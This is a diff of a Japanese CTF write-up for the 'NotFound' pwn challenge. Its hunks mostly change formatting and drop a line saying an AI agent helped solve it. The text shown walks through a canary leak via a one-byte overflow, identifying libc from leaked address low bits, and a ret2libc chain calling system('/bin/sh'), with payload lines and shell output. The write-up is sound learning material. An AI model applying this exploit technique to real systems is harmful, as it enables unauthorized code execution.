@@ -1,16 +1,14 @@
 ---
-title: "BSides Algiers 2k26 CTF: NotFound（pwn・50 点）"
+title: 'BSides Algiers 2k26 CTF: NotFound（pwn・50 点）'
 slug: bsides-2k26-not-found
 date: 2026-12-19
 kind: writeup
 field: security
-summary: "libc が配られない ret2libc の問題。1 バイトのはみ出しでカナリアを漏らし、関数の番地の下位 12 ビットから libc の版を特定して、system(\"/bin/sh\") を呼ぶまでの記録。"
+summary: libc が配られない ret2libc の問題。1 バイトのはみ出しでカナリアを漏らし、関数の番地の下位 12 ビットから libc の版を特定して、system("/bin/sh") を呼ぶまでの記録。
 draft: false
 ---
 
 BSides Algiers 2k26 CTF の pwn の問題「NotFound」の writeup。libc が配られないので、漏らした番地の下 3 桁から版を割り出すのが主題。
-
-解くときには AI のエージェントを使った。以下は、そのときの記録を整理したもの。
 
 > I just started learning pwn. They said this one is easy, but we lost libc.
 > I don't know what to do. Can you help me?
@@ -41,7 +39,7 @@ void vuln() {
 
 逆アセンブルで分かること:
 
-```
+```plain
 401291: movq %fs:0x28, %rax        ← カナリアあり
 40129a: movq %rax, -0x8(%rbp)      ← カナリアは rbp-8
 4012b4: leaq -0x30(%rbp), %rax     ← buf は rbp-0x30
@@ -82,7 +80,7 @@ for n in ("puts", "printf", "read", "setvbuf", "__libc_start_main"):
 payload = b"B" * 40 + p64(canary) + p64(rbp) + chain + p64(VULN)
 ```
 
-```
+```plain
 puts              0x7f0983adada0
 printf            0x7f0983aba680
 read              0x7f0983b6e8a0
@@ -94,7 +92,7 @@ __libc_start_main 0x7f0983a83dc0
 
 番地は毎回変わるが、libc はページ（0x1000）単位で置かれるので、**下位 12 ビットは変わらない**。この「下 3 桁」の組み合わせで版が決まる。公開の libc データベース（libc.rip）に投げた。
 
-```
+```plain
 $ curl -X POST https://libc.rip/api/find -H 'Content-Type: application/json' \
     -d '{"symbols":{"puts":"da0","printf":"680","read":"8a0","setvbuf":"540","__libc_start_main":"dc0"}}'
 ```
@@ -102,7 +100,7 @@ $ curl -X POST https://libc.rip/api/find -H 'Content-Type: application/json' \
 結果は 1 件に絞れた: **`libc6_2.35-0ubuntu3.18_amd64`**。
 
 | 記号 | オフセット |
-|---|---|
+| --- | --- |
 | `puts` | 0x80da0 |
 | `system` | 0x50d00 |
 | `"/bin/sh"` | 0x1d8678 |
@@ -125,7 +123,7 @@ payload = b"D" * 40 + p64(canary) + p64(rbp) \
 
 ## 実行結果
 
-```
+```plain
 canary 0x964f502c8965c800 puts 0x7f0cdb1edda0 libc base 0x7f0cdb16d000
 Not found.
 uid=1000(ctf) gid=1000(ctf) groups=1000(ctf)
